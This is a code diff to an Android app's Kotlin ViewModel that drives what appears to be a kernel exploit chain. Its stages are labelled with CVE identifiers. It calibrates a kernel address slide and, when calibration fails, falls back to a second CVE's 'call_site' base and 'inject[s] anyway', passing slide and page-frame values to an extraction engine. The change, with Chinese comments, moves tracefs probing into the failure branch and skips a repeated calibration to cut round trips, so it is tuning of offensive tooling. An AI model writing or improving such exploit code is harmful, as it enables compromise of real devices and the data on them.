@@ -620,18 +620,19 @@ internal class RunModel(app: Application) : AndroidViewModel(app) {
         }
         log("[guard] boot_id=${bootId.take(8).ifEmpty { "?" }} lastOk=${lastOk?.take(8) ?: "none"}")
 
-        val allowed = EkCalib.tracefsAllowed(app)
-        log("· tracefs check: ${if (allowed) "ok" else "restricted (calibration uses perf)"}")
-
-        stage = "CVE-2026-98937 · 事件自检"
-        val preflightOk = EkCalib.preflight(app, ::log)
-        log("· preflight: ${if (preflightOk) "tracefs events available" else "tracefs events denied (calibration falls back to perf)"}")
-
+        // 9.7xx: tracefs 放行度探测 + 事件自检原先无条件跑在关键路径上（3–4 次往返、
+        // 一次 push 脚本），结果只进日志、不决定成败。现在挪到标定失败的兜底分支：
+        // 标定成功时它们纯属噪声，失败时才是解释「为什么退到 call_site 注入」的证据。
         stage = "CVE-2026-98937 · 标定（自有）"
         val own = EkCalib.calibrateOwn(app, ::log)
         val slideHex: String?
         if (own == null) {
             slideHex = null
+            val allowed = EkCalib.tracefsAllowed(app)
+            stage = "CVE-2026-98937 · 事件自检"
+            val preflightOk = EkCalib.preflight(app, ::log)
+            log("· tracefs check: ${if (allowed) "ok" else "restricted (calibration uses perf)"}")
+            log("· preflight: ${if (preflightOk) "tracefs events available" else "tracefs events denied (calibration falls back to perf)"}")
             log("! calibration gave no slide: fall back to CVE-2026-98260 base (call_site); inject anyway")
         } else {
             slideHex = own.first
@@ -649,6 +650,9 @@ internal class RunModel(app: Application) : AndroidViewModel(app) {
                 safeMode = false,
                 slideHex = slideHex,
                 pfnBaseHex = own?.second?.ifBlank { null },
+                // 本轮已在本方法内跑过 calibrateOwn：不要再让 ExtractEngine 在
+                // needsExternalCal 分支里重跑一遍（+7 次往返）。
+                skipExternalCal = true,
             )
         }
         log("---- result: ${outcome.stage} ok=${outcome.ok} ----")
